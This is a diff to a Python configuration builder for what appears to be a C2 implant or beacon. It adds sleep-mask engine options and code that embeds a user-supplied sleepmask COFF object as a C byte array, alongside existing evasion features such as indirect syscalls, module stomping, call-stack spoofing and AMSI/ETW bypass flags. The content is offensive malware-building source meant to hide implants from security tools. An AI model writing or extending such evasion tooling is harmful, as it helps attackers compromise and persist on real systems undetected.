@@ -96,6 +96,10 @@ def parse_args() -> argparse.Namespace:
                    default=True, help="HellsHall indirect syscalls (default: enabled)")
     p.add_argument("--beacon-gate", action=argparse.BooleanOptionalAction, default=True,
                    help="Beacon Gate (requires UDRL mask; default: enabled)")
+    p.add_argument("--sleep-mask", choices=["none", "default", "ekko", "udrl"],
+                   default="default", help="Sleep mask engine (default: heap-XOR default)")
+    p.add_argument("--sleepmask-coff", default="",
+                   help="Path to a sleepmask COFF (.o) to embed; required for --sleep-mask udrl")
     p.add_argument("--module-stomp", default=False, action="store_true",
                    help="Module stomping (x64)")
     p.add_argument("--callstack-spoof", choices=["none", "wmi", "rpc", "custom"],
@@ -114,6 +118,16 @@ def build_config(args: argparse.Namespace) -> Config:
         aes_key = raw[:32].ljust(32, b"\x00")
     technique = (args.injection_technique
                  or EXECUTION_METHOD_MAP[args.execution_method])
+    sleepmask_coff_define = ""
+    if args.sleepmask_coff:
+        coff = Path(args.sleepmask_coff).read_bytes()
+        coff_hex = ", ".join(f"0x{b:02x}" for b in coff)
+        sleepmask_coff_define = (
+            f"#define SLEEPMASK_COFF_SIZE {len(coff)}\n"
+            f"static const unsigned char SLEEPMASK_COFF[{len(coff)}] = {{{coff_hex}}};"
+        )
+    elif args.sleep_mask == "udrl":
+        raise SystemExit("--sleep-mask udrl requires --sleepmask-coff <file.o>")
     return Config(
         uuid=args.uuid,
         aes_key=aes_key,
@@ -132,6 +146,8 @@ def build_config(args: argparse.Namespace) -> Config:
         transport=args.transport,
         commands=[c.lower() for c in args.commands],
         injection_technique=technique,
+        sleep_mask=args.sleep_mask,
+        sleepmask_coff_define=sleepmask_coff_define,
         evasion=EvasionFlags(
             amsi=args.amsi,
             etw=args.etw,
